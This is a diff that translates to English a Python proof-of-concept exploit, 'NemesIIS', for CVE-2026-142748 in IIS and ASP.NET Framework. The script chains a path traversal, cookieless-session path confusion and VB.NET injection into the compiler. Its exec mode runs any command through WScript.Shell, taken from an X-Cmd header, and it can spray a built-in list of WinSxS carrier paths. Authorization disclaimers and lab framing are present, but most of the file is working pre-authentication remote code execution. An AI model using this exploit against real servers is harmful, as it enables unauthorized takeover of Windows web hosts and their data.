@@ -1,50 +1,50 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
 """
-NemesIIS / CVE-2026-142748 - laboratorio e PoC
-==============================================
+NemesIIS / CVE-2026-142748 - lab and PoC
+========================================
 
-USO APENAS EM SISTEMAS QUE VOCE POSSUI OU TEM AUTORIZACAO ESCRITA.
-Este script foi feito para um lab isolado (Kali -> Windows/IIS) e para
-conteudo educacional.
+USE ONLY ON SYSTEMS YOU OWN OR HAVE WRITTEN AUTHORIZATION TO TEST.
+This script is built for an isolated lab (Kali -> Windows/IIS) and for
+educational content.
 
-O que ele faz
--------------
-Envia UMA requisicao GET crua (socket, sem normalizacao do cliente HTTP) que
-encadeia tres falhas do IIS + ASP.NET Framework:
+What it does
+------------
+Sends ONE raw GET request (socket, no HTTP-client normalization) that chains
+three flaws in IIS + ASP.NET Framework:
 
-  Gadget A - traversal com "..." no caminho legado (targetFramework < 4.6.2)
-  Gadget B - confusao path/query no filtro de sessao cookieless "/(X(A))/"
-  Gadget C - injecao de VB.NET no #ExternalSource("arquivo") do compilador
+  Gadget A - "..." traversal on the legacy path (targetFramework < 4.6.2)
+  Gadget B - path/query confusion in the cookieless session filter "/(X(A))/"
+  Gadget C - VB.NET injection into the compiler's #ExternalSource("file")
 
-O codigo injetado roda em Shared Sub New (.cctor) antes da excecao de PathInfo.
-No modo check ele grava "NEMESIIS-RCE:<hostname>" e o header X-NemesIIS.
-No modo exec ele executa um comando via WScript.Shell e devolve o stdout.
+The injected code runs in Shared Sub New (.cctor) before the PathInfo exception.
+In check mode it writes "NEMESIIS-RCE:<hostname>" and the X-NemesIIS header.
+In exec mode it runs a command via WScript.Shell and returns its stdout.
 
-Exemplos
+Examples
 --------
-  # so verifica (nao executa comando)
+  # just verify (does not run a command)
   python3 nemesiis.py --target http://192.168.56.20 --check
 
-  # executa whoami (comando vai no header X-Cmd, sem limite de tamanho)
+  # run whoami (command goes in the X-Cmd header, no size limit)
   python3 nemesiis.py --target http://192.168.56.20 --cmd "whoami"
 
-  # comando com barras/espacos
+  # command with slashes/spaces
   python3 nemesiis.py --target http://192.168.56.20 \
       --cmd "cmd /c dir C:\\inetpub\\wwwroot"
 
-  # carrier padrao do lab: C:\\poc\\carrier.aspx (criado pelo setup_windows.ps1)
+  # default lab carrier: C:\\poc\\carrier.aspx (created by setup_windows.ps1)
   python3 nemesiis.py --target http://192.168.56.20 --check
 
-  # variante do writeup: default.aspx stock do WinSxS (em builds onde ele compila)
+  # writeup variant: stock WinSxS default.aspx (on builds where it compiles)
   python3 nemesiis.py --target http://192.168.56.20 --check --stock
 
-  # mostrar a requisicao sem enviar (para colar no Burp Repeater)
+  # show the request without sending it (to paste into Burp Repeater)
   python3 nemesiis.py --target http://192.168.56.20 --check --dry-run
 
-Creditos: pesquisa original de Adam Kues / Searchlight Cyber; PoCs publicos
-de dinosn (MIT) e stevenyu113228, adaptados e unificados aqui. Kit, banner e
-demo por eduxcode (github.com/eduxcode).
+Credits: original research by Adam Kues / Searchlight Cyber; public PoCs by
+dinosn (MIT) and stevenyu113228, adapted and unified here. Kit, banner and demo
+by eduxcode (github.com/eduxcode).
 """
 
 import argparse
@@ -60,33 +60,34 @@ import uuid
 from urllib.parse import urlsplit
 
 # ---------------------------------------------------------------------------
-# Constantes da injecao VB.NET
+# VB.NET injection constants
 # ---------------------------------------------------------------------------
-LS = chr(0x2028)  # LINE SEPARATOR -> quebra de linha no codigo VB gerado
-LQ = chr(0x201C)  # aspas curvas: abrem/fecham string VB e sao validas em nome de arquivo
-RQ = chr(0x201D)  # fecha o #ExternalSource("...") e permite sair da string
+LS = chr(0x2028)  # LINE SEPARATOR -> line break in the generated VB code
+LQ = chr(0x201C)  # curly quotes: open/close a VB string and are valid in a file name
+RQ = chr(0x201D)  # closes #ExternalSource("...") and lets us break out of the string
 
 HEADER_MARK = "X-NemesIIS"
 HEADER_CMD = "X-Cmd"
 
-# Carrier .aspx que o lab cria em C:\poc\carrier.aspx (ver setup_windows.ps1).
-# No Windows 11 25H2 o default.aspx do WinSxS e um arquivo de texto que depende
-# de master pages e recursos globais, entao ele nao compila sozinho e nao serve
-# como carrier. Qualquer .aspx compilavel alcancavel pelo traversal serve: o
-# que importa e que o ASP.NET monte o #ExternalSource com o caminho injetado.
+# .aspx carrier the lab creates at C:\poc\carrier.aspx (see setup_windows.ps1).
+# On Windows 11 25H2 the WinSxS default.aspx is a text file that depends on
+# master pages and global resources, so it does not compile on its own and is
+# not usable as a carrier. Any compilable .aspx reachable by the traversal
+# works: what matters is that ASP.NET builds #ExternalSource with the injected
+# path.
 DEFAULT_CARRIER = "poc/carrier.aspx"
 
-# Geometria do lab (verificada contra o alvo Windows 11 25H2):
+# Lab geometry (verified against the Windows 11 25H2 target):
 #   s_count = 4 * traversals + 16
-# O mapa completo deu uma diagonal perfeita (trav=3 -> s=28/30, trav=4 ->
-# s=32/34, ... trav=10 -> s=56/58). Para o default.aspx stock do WinSxS o
-# offset muda (+24 em vez de +16), por isso --s-count permite ajustar.
+# The full map gave a perfect diagonal (trav=3 -> s=28/30, trav=4 -> s=32/34,
+# ... trav=10 -> s=56/58). For the stock WinSxS default.aspx the offset changes
+# (+24 instead of +16), which is why --s-count lets you tune it.
 S_COUNT_OFFSET = 16
 
 # ---------------------------------------------------------------------------
-# UI do terminal - mesmo estilo do nginx2root-lab
-# (github.com/eduxcode/nginx2root-lab): banner com gradiente, tags [01],
-# regua fina e marcadores ✓ / ! / ✗ / →.
+# Terminal UI - same style as nginx2root-lab
+# (github.com/eduxcode/nginx2root-lab): gradient banner, [01] tags,
+# thin rule and ✓ / ! / ✗ / → markers.
 # ---------------------------------------------------------------------------
 AUTHOR = "eduxcode"
 AUTHOR_URL = "https://github.com/eduxcode"
@@ -160,20 +161,20 @@ def bad(text):   print("     %s %s" % (red("✗"), text))
 def arrow(text): print("     %s %s" % (blue("→"), text))
 def note(text):  print("       %s" % grey(text))
 
-# Copias do ASP.NET Web Administration Tool default.aspx dentro do WinSxS.
-# Em builds antigas o arquivo e DCS-compressed e compila como VB.NET; no
-# Windows 11 25H2 ele e texto e depende de master/resources, por isso o lab
-# usa o carrier proprio em C:\poc\carrier.aspx. A lista fica para --stock.
+# Copies of the ASP.NET Web Administration Tool default.aspx inside WinSxS.
+# On older builds the file is DCS-compressed and compiles as VB.NET; on
+# Windows 11 25H2 it is plain text and depends on master/resources, so the
+# lab uses its own carrier at C:\poc\carrier.aspx. The list is for --stock.
 WINSXS_DIRS = (
-    # x86 - Windows Server 2019/2016 e Windows Server 2022 (testados em VMs)
+    # x86 - Windows Server 2019/2016 and Windows Server 2022 (tested in VMs)
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_ed855a5f1b45acc8",  # 2019, 4.7.2
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_fcbb17e70d035e22",  # 2016, 4.6.2
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515",  # 2022, 4.8
     # Windows Server 2025 / Windows 11 LTSC 2024 in-box 4.8.1
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15912.0_none_f151494915932ca3",
-    # Windows 11 in-box 4.8.1 (nome do meio da Microsoft)
+    # Windows 11 in-box 4.8.1 (Microsoft's middle name)
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_e62aa92153a1f37b",
-    # Instaladores offline 4.6.2 - 4.8.1
+    # Offline installers 4.6.2 - 4.8.1
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_ef68d661186ea5c4",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15744.161_none_e43af07bbe6f8f08",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15744.551_none_e43af837be6f8353",
@@ -191,7 +192,7 @@ WINSXS_DIRS = (
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9264.16426_none_fc7b055433d7bfcb",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9248.17035_none_f81f0c383ace71ee",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9232.17020_none_f7103b643bc2143f",
-    # amd64 - mesmas builds
+    # amd64 - same builds
     "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_a5d8238806c983c2",
     "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_b50de10ff887351c",
     "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f",
@@ -213,13 +214,13 @@ WINSXS_DIRS = (
     "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9264.16426_none_b4cdce7d1f5b96c5",
     "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9248.17035_none_b071d561265248e8",
     "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9232.17020_none_af63048d2745eb39",
-    # ARM64 - Windows 11 ARM64 e instalador 4.8.1
+    # ARM64 - Windows 11 ARM64 and 4.8.1 installer
     "arm64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_9e7d71a83f25cbb9",
     "arm64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15912.0_none_a9a411d0011704e1",
     "arm64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_a7bb9ee803f27e02",
 )
 
-# Versoes de System.Web.dll que ja contem a correcao de 2026-12-08.
+# System.Web.dll versions that already contain the 2026-12-08 fix.
 FIXED_BUILDS = {
     "4.8.1": (4, 8, 9366, 0),
     "4.8": (4, 8, 4813, 0),
@@ -228,7 +229,7 @@ FIXED_BUILDS = {
 
 
 def enc(s):
-    """URL-encode somente o necessario, mantendo o segmento curto."""
+    """URL-encode only what is needed, keeping the segment short."""
     out = []
     for ch in s:
         if ch == LQ:
@@ -249,7 +250,7 @@ def enc(s):
 
 
 def marker_body(nonce):
-    """Corpo VB que apenas prova execucao: body + header, sem rodar comando."""
+    """VB body that only proves execution: body + header, no command run."""
     return (
         ":" + RQ + ",1)",
         "#If P=0",
@@ -271,7 +272,7 @@ def marker_body(nonce):
 
 
 def exec_body(nonce, cmd=None):
-    """Corpo VB que executa cmd (via X-Cmd por padrao) e devolve stdout."""
+    """VB body that runs cmd (via X-Cmd by default) and returns stdout."""
     if cmd is None:
         source = "HttpContext.Current.Request.Headers(" + LQ + HEADER_CMD + RQ + ")"
     else:
@@ -283,8 +284,9 @@ def exec_body(nonce, cmd=None):
         "End Sub",
         "Shared Sub New",
         "Dim r=HttpContext.Current.Response",
-        # NAO use "&o": em VB "&O" e o prefixo de literal octal e o compilador
-        # responde "BC30035: Syntax error". "&w" nao colide com &H/&O/&B.
+        # Do NOT use "&o": in VB "&O" is the octal-literal prefix and the
+        # compiler answers "BC30035: Syntax error". "&w" does not collide
+        # with &H/&O/&B.
         "Dim w=CreateObject(" + LQ + "WScript.Shell" + RQ + ").Exec(" + source + ")",
         "r.Write(" + LQ + tag + RQ + "&w.StdOut.ReadAll())",
         "r.End",
@@ -297,23 +299,23 @@ def exec_body(nonce, cmd=None):
 
 
 def build_path(carrier, body, uniq, s_count=None, backtracks=14, traversals=4):
-    """Monta o path completo com os tres gadgets.
+    """Build the full path with the three gadgets.
 
-    O segmento injetado precisa ficar <= 255 caracteres DEPOIS de decodificado
-    (UrlSegmentMaxLength do HTTP.sys). O padding uniq e de tamanho fixo e
-    aleatorio: Shared Sub New (.cctor) roda uma vez por unidade de compilacao,
-    entao cada request precisa de um virtual path novo.
+    The injected segment must stay <= 255 characters AFTER decoding
+    (HTTP.sys UrlSegmentMaxLength). The uniq padding is fixed-size and random:
+    Shared Sub New (.cctor) runs once per compilation unit, so every request
+    needs a fresh virtual path.
 
-    carrier: caminho do .aspx relativo a raiz do drive, com "/" (ex.:
-    "poc/carrier.aspx" ou "Windows/WinSxS/<dir>/default.aspx").
+    carrier: path of the .aspx relative to the drive root, using "/" (e.g.
+    "poc/carrier.aspx" or "Windows/WinSxS/<dir>/default.aspx").
 
-    traversals: quantos "/..." antes do carrier. Do webroot
-    (C:\\inetpub\\wwwroot) ate a raiz do drive sao 2; a partir dai os "..." sao
-    grampeados na raiz pelo path handling legado.
+    traversals: how many "/..." before the carrier. From the webroot
+    (C:\\inetpub\\wwwroot) to the drive root is 2; from there on the "..." are
+    clamped at the root by legacy path handling.
 
-    s_count: padding do ultimo segmento. Se None, usa a formula do lab
-    (4 * traversals + 16). O valor certo desloca o path para dentro da janela
-    que dispara o branch legado sem estourar o limite de URL.
+    s_count: padding of the last segment. If None, uses the lab formula
+    (4 * traversals + 16). The right value shifts the path into the window that
+    triggers the legacy branch without blowing the URL limit.
     """
     if s_count is None:
         s_count = 4 * traversals + S_COUNT_OFFSET
@@ -323,8 +325,9 @@ def build_path(carrier, body, uniq, s_count=None, backtracks=14, traversals=4):
         + "/..." * traversals
         + "/" + carrier.strip("/")
         + "/" + "s" * s_count
-        # Gadget B: sao DUAS barras invertidas antes de cada ".." na query.
-        # Com uma barra o ASP.NET reduz o path e responde "leading .." (500).
+        # Gadget B: there are TWO backslashes before each ".." in the query.
+        # With one backslash ASP.NET reduces the path and answers
+        # "leading .." (500).
         + "/..?" + "\\\\.." * backtracks + "?x"
     )
 
@@ -332,14 +335,14 @@ def build_path(carrier, body, uniq, s_count=None, backtracks=14, traversals=4):
 def parse_target(target):
     parts = urlsplit(target if "://" in target else "http://" + target)
     if parts.scheme not in ("http", "https") or not parts.hostname:
-        raise SystemExit("[-] alvo invalido: use http://IP ou https://host")
+        raise SystemExit("[-] invalid target: use http://IP or https://host")
     tls = parts.scheme == "https"
     port = parts.port or (443 if tls else 80)
     return parts.scheme, parts.hostname, port, tls
 
 
 def send(host, port, tls, request, timeout, insecure=False):
-    r"""Envia a requisicao por socket cru para preservar \, .. e %-encoding."""
+    r"""Send the request over a raw socket to preserve \, .. and %-encoding."""
     sock = socket.create_connection((host, port), timeout=timeout)
     try:
         if tls:
@@ -401,31 +404,31 @@ def split_response(raw):
 
 def explain_400(body):
     if b"Invalid URL" in body:
-        return "http.sys recusou a URL (URL invalida)"
+        return "http.sys rejected the URL (invalid URL)"
     if len(body) <= 16 and b"Bad Request" in body:
-        return "IIS respondeu 400 seco: build CORRIGIDA (patch de 2026-12-08)"
+        return "IIS answered a bare 400: PATCHED build (2026-12-08 patch)"
     if b"maxUrlLength" in body:
-        return "ASP.NET recusou pelo tamanho antes de compilar (maxUrlLength)"
+        return "ASP.NET rejected on size before compiling (maxUrlLength)"
     if b"potentially dangerous Request.Path" in body:
-        return "ASP.NET recusou caractere invalido no path"
+        return "ASP.NET rejected an invalid character in the path"
     if b"Runtime Error" in body:
-        return "um modulo da aplicacao falhou nessa URL"
+        return "an application module failed on this URL"
     low = body.lower()
     if b"nginx" in low or b"tengine" in low:
-        return "um proxy/WAF na frente do IIS recusou"
+        return "a proxy/WAF in front of IIS rejected it"
     if not body:
-        return "corpo vazio: front-end/WAF recusou antes do IIS"
+        return "empty body: a front-end/WAF rejected it before IIS"
     return None
 
 
 def probe_build(host, port, tls, timeout, insecure):
-    """Le a versao do ASP.NET num erro detalhado de pagina inexistente."""
+    """Read the ASP.NET version from a detailed error on a missing page."""
     try:
         raw = send(host, port, tls, build_request(
             "%s:%d" % (host, port) if port not in (80, 443) else host,
             "/a%22b.aspx"), timeout, insecure)
     except OSError as exc:
-        warn("probe de build falhou: %s" % exc)
+        warn("build probe failed: %s" % exc)
         return None
     found = re.search(rb"ASP\.NET Version:\s*([\d.]+)", raw)
     return found.group(1).decode("ascii") if found else None
@@ -435,7 +438,7 @@ def describe_build(version):
     try:
         parts = tuple(int(p) for p in version.split("."))
     except ValueError:
-        return "build nao classificada: %s" % version
+        return "unclassified build: %s" % version
     parts = (parts + (0, 0, 0, 0))[:4]
     if parts[:2] == (4, 8) and parts[2] >= 9000:
         line = "4.8.1"
@@ -444,49 +447,49 @@ def describe_build(version):
     elif parts[:2] == (4, 7):
         line = "4.7"
     elif parts[:2] == (4, 6):
-        return "linha 4.6 (afetada a partir da 4.6.2); confira os updates no servidor"
+        return "4.6 line (affected from 4.6.2 on); check the updates on the server"
     else:
-        return "build fora da faixa conhecida: %s" % version
+        return "build outside the known range: %s" % version
     if parts >= FIXED_BUILDS[line]:
-        return "ASP.NET %s - patch de dezembro/2026 instalado (NAO vulneravel)" % version
-    return "ASP.NET %s - ANTES do patch de dezembro/2026 (vulneravel se o resto bater)" % version
+        return "ASP.NET %s - December 2026 patch installed (NOT vulnerable)" % version
+    return "ASP.NET %s - BEFORE the December 2026 patch (vulnerable if the rest matches)" % version
 
 
 def main():
     ap = argparse.ArgumentParser(
-        description="NemesIIS (CVE-2026-142748) - PoC para lab autorizado",
+        description="NemesIIS (CVE-2026-142748) - PoC for an authorized lab",
         formatter_class=argparse.RawDescriptionHelpFormatter,
-        epilog="Use somente em sistemas que voce possui ou tem autorizacao escrita.")
+        epilog="Use only on systems you own or have written authorization to test.")
     ap.add_argument("--no-banner", action="store_true",
-                    help="nao mostra o banner de creditos (bom para scripts)")
+                    help="do not show the credits banner (good for scripts)")
     ap.add_argument("--target", required=True,
-                    help="IP/host do IIS: http://192.168.56.20, host:8080, https://...")
+                    help="IIS IP/host: http://192.168.56.20, host:8080, https://...")
     mode = ap.add_mutually_exclusive_group()
     mode.add_argument("--check", action="store_true",
-                      help="apenas prova de execucao (body NEMESIIS-RCE + header); padrao")
+                      help="only proof of execution (NEMESIIS-RCE body + header); default")
     mode.add_argument("--cmd", metavar="CMD",
-                      help="executa CMD via WScript.Shell e mostra o stdout")
+                      help="run CMD via WScript.Shell and print its stdout")
     ap.add_argument("--inline-cmd", action="store_true",
-                    help="coloca o comando dentro da URL em vez do header X-Cmd "
-                         "(sem '/', limite ~255 bytes)")
+                    help="put the command inside the URL instead of the X-Cmd header "
+                         "(no '/', ~255-byte limit)")
     ap.add_argument("--carrier", default=DEFAULT_CARRIER,
-                    help="caminho do .aspx carrier relativo a raiz do drive "
-                         "(padrao: %s)" % DEFAULT_CARRIER)
+                    help="carrier .aspx path relative to the drive root "
+                         "(default: %s)" % DEFAULT_CARRIER)
     ap.add_argument("--winsxs", action="append",
-                    help="atalho para usar Windows/WinSxS/<dir>/default.aspx como "
-                         "carrier (repetivel)")
+                    help="shortcut to use Windows/WinSxS/<dir>/default.aspx as the "
+                         "carrier (repeatable)")
     ap.add_argument("--stock", action="store_true",
-                    help="tenta a lista embutida de default.aspx do WinSxS")
+                    help="try the built-in list of WinSxS default.aspx")
     ap.add_argument("--arch", choices=["x86", "amd64", "arm64", "all"], default="all",
-                    help="filtra a lista de --stock (padrao: all)")
+                    help="filter the --stock list (default: all)")
     ap.add_argument("--s-count", type=int, default=None,
-                    help="padding do ultimo segmento (padrao: 4*traversals+16)")
+                    help="padding of the last segment (default: 4*traversals+16)")
     ap.add_argument("--backtracks", type=int, default=14, help=argparse.SUPPRESS)
     ap.add_argument("--traversals", type=int, default=4, help=argparse.SUPPRESS)
     ap.add_argument("--timeout", type=float, default=20.0)
-    ap.add_argument("--insecure", action="store_true", help="nao validar TLS")
+    ap.add_argument("--insecure", action="store_true", help="do not validate TLS")
     ap.add_argument("--dry-run", action="store_true",
-                    help="imprime a requisicao crua e nao envia")
+                    help="print the raw request and do not send it")
     ap.add_argument("--verbose", action="store_true")
     args = ap.parse_args()
 
@@ -508,7 +511,7 @@ def main():
                     for w in WINSXS_DIRS
                     if args.arch == "all" or w.startswith(args.arch + "_")]
         if not carriers:
-            raise SystemExit("[-] nenhum candidato WinSxS para arch=%s" % args.arch)
+            raise SystemExit("[-] no WinSxS candidate for arch=%s" % args.arch)
     else:
         carriers = [args.carrier]
 
@@ -516,19 +519,19 @@ def main():
         else 4 * args.traversals + S_COUNT_OFFSET
 
     stage(1, "SETUP", "%s://%s:%d" % (scheme, host, port))
-    arrow("modo       " + ("exec: " + args.cmd if exec_mode else "check"))
+    arrow("mode       " + ("exec: " + args.cmd if exec_mode else "check"))
     if len(carriers) == 1:
         arrow("carrier    " + carriers[0])
     else:
-        arrow("carrier    %d candidato(s) WinSxS" % len(carriers))
-    arrow("geometria  trav=%d s=%d backtracks=%d" %
+        arrow("carrier    %d WinSxS candidate(s)" % len(carriers))
+    arrow("geometry   trav=%d s=%d backtracks=%d" %
           (args.traversals, s_count, args.backtracks))
 
     nonce = uuid.uuid4().hex[:8]
     started = time.monotonic()
     rejects = forbidden = 0
 
-    stage(2, "SEND", "%d requisicao(oes) · nonce %s" % (len(carriers), nonce))
+    stage(2, "SEND", "%d request(s) · nonce %s" % (len(carriers), nonce))
 
     for idx, carrier in enumerate(carriers, 1):
         uniq = "".join(random.choices(string.ascii_letters, k=6))
@@ -546,9 +549,9 @@ def main():
               (idx, len(carriers), cyan(label),
                grey("seg %d/%d bytes" % (len(decoded), 255))))
         if len(decoded) > 255:
-            warn("segmento decodificado > 255; reduza o comando ou use --inline-cmd")
+            warn("decoded segment > 255; shorten the command or use --inline-cmd")
         if args.dry_run:
-            note("requisicao crua (para colar no Burp Repeater):")
+            note("raw request (to paste into Burp Repeater):")
             print()
             print(raw.decode("latin-1"))
             return
@@ -556,7 +559,7 @@ def main():
         try:
             resp = send(host, port, tls, raw, args.timeout, args.insecure)
         except OSError as exc:
-            bad("erro de rede: %s" % exc)
+            bad("network error: %s" % exc)
             continue
 
         head, status, rbody = split_response(resp)
@@ -569,7 +572,7 @@ def main():
             if b"200" in status.encode() and tag in rbody:
                 out = rbody.split(tag, 1)[1]
                 stage(3, "RESULT", status)
-                ok(bold(green("RCE confirmado")) + "  comando executado no alvo")
+                ok(bold(green("RCE confirmed")) + "  command executed on the target")
                 if len(carriers) > 1:
                     arrow("carrier    " + carrier)
                 rule = grey("     " + "─" * 60)
@@ -582,7 +585,7 @@ def main():
             h = re.search(rb"(?im)^x-nemesiis:[ \t]*" + nonce.encode() + rb"[ \t]*\r?$", head)
             if m or h:
                 stage(3, "RESULT", status)
-                ok(bold(green("VULNERAVEL")) + "  execucao pre-auth confirmada")
+                ok(bold(green("VULNERABLE")) + "  pre-auth execution confirmed")
                 if m:
                     arrow("body    NEMESIIS-RCE:" + yellow(m.group(1).decode("latin-1")))
                 if h:
@@ -602,29 +605,29 @@ def main():
             rejects = 0
         forbidden = forbidden + 1 if " 403 " in status else 0
         if rejects >= 2:
-            warn("dois 400 seguidos: o build corrigido rejeita a URL; parando")
+            warn("two 400s in a row: the patched build rejects the URL; stopping")
             break
         if forbidden >= 3:
-            warn("tres 403 seguidos: filtro/politica bloqueia o formato; parando")
+            warn("three 403s in a row: a filter/policy blocks the format; stopping")
             break
 
     if args.dry_run:
         return
 
-    stage(3, "RESULT", "nenhum candidato confirmou")
-    bad("nao confirmado em %d candidato(s) %s" %
+    stage(3, "RESULT", "no candidate confirmed")
+    bad("not confirmed across %d candidate(s) %s" %
         (idx, grey("(%.1fs)" % (time.monotonic() - started))))
     version = probe_build(host, port, tls, args.timeout, args.insecure)
     if version:
         arrow(describe_build(version))
     else:
-        warn("sem versao de ASP.NET no erro; confira no Windows:")
+        warn("no ASP.NET version in the error; check on Windows:")
         note("(Get-Item C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\System.Web.dll).FileVersion")
-    arrow("confira se o carrier existe e se o app compila .aspx:")
+    arrow("check that the carrier exists and the app compiles .aspx:")
     note("Test-Path C:\\poc\\carrier.aspx")
     note("iisreset")
-    arrow("se estiver usando o default.aspx stock do WinSxS, ajuste a geometria:")
-    note("--stock --s-count 40   (trav=4; no 25H2 o arquivo stock nao compila)")
+    arrow("if using the stock WinSxS default.aspx, tune the geometry:")
+    note("--stock --s-count 40   (trav=4; on 25H2 the stock file does not compile)")
     sys.exit(1)
 
 
